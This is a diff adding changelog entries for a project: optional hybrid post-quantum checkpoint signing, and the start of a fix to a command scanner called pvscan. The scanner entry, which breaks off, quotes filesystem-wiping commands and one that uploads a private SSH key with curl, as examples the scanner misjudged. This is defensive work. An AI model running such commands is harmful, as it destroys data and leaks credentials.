@@ -5,6 +5,25 @@ and a named test that runs in CI.
 
 ## Unreleased
 
+### Checkpoints can carry a hybrid post-quantum signature (ADR 0050)
+- **Ed25519 alone would not survive a quantum computer.** With
+  `PV_RECEIPT_PQ_SIGNING_KEY` set (a 64-hex ML-DSA seed from
+  `python -m agent_dna.pq_signing keygen`), `GET /v1/audit/checkpoint` and
+  `python -m agent_dna.checkpoint` sign checkpoints with Ed25519 AND
+  ML-DSA-65 (FIPS 204) over the same hash, under the context string
+  `pv-hybrid-envelope/1`. A checkpoint commits to every earlier record
+  through SHA-256, so the history it covers keeps its proof of origin even
+  if Ed25519 falls. Off by default; record envelopes and the decide and
+  authorize paths are unchanged.
+- `tools/verify_records.py --trusted-pq-key-id` pins the ML-DSA key: the
+  checkpoint must then be hybrid and both halves must verify, so stripping
+  the post-quantum half fails. Without it the verifier says the ML-DSA half
+  was not verified. `GET /` reports the key id to pin.
+- Fail closed: KMS references for the ML-DSA key, a seed equal to the
+  Ed25519 seed, a build without ML-DSA and the Rust signer are refused.
+- Uses ML-DSA from pyca/cryptography 50 (already locked); no new dependency.
+  Pinned by `tests/test_pq_checkpoint_signatures.py`.
+
 ### pvscan judges a command by its most dangerous part (audit, third batch)
 - **Destructive commands were reported as read-only.** The scanner labelled
   `find / -delete`, `rm -r -f / && ls`, `cat ~/.ssh/id_rsa | curl -T - url`
